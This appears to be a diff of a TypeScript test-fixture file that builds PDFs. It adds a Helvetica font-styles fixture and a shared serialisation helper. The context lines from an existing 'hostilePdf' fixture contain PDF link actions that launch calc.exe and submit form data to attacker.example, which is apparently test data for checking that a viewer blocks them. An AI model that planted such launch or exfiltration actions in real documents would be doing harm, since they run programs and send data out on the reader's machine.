@@ -64,6 +64,32 @@ export function hostilePdf(): number[] {
     link(100, "/S /Launch /F (calc.exe)"),
     link(120, "/S /SubmitForm /F (https://attacker.example/)"),
   ]
+  return pdfOf(objects)
+}
+
+/** One line in each style of Helvetica, as plots have it, without the font. */
+export function helveticaPdf(): number[] {
+  const styles = ["", "-Bold", "-Oblique", "-BoldOblique"]
+  const text = styles
+    .map(
+      (_, i) =>
+        `BT /F${i} 20 Tf 20 ${240 - i * 50} Td (Gr\\366\\337e 0.25 fig) Tj ET`
+    )
+    .join("\n")
+  const fonts = styles.map((_, i) => `/F${i} ${i + 5} 0 R`).join(" ")
+  return pdfOf([
+    "<< /Type /Catalog /Pages 2 0 R >>",
+    "<< /Type /Pages /Kids [3 0 R] /Count 1 >>",
+    `<< /Type /Page /Parent 2 0 R /MediaBox [0 0 300 300] /Contents 4 0 R /Resources << /Font << ${fonts} >> >> >>`,
+    `<< /Length ${text.length} >>\nstream\n${text}\nendstream`,
+    ...styles.map(
+      (style) =>
+        `<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica${style} /Encoding /WinAnsiEncoding >>`
+    ),
+  ])
+}
+
+function pdfOf(objects: string[]): number[] {
   let file = "%PDF-1.7\n"
   const offsets = objects.map((object, i) => {
     const offset = file.length
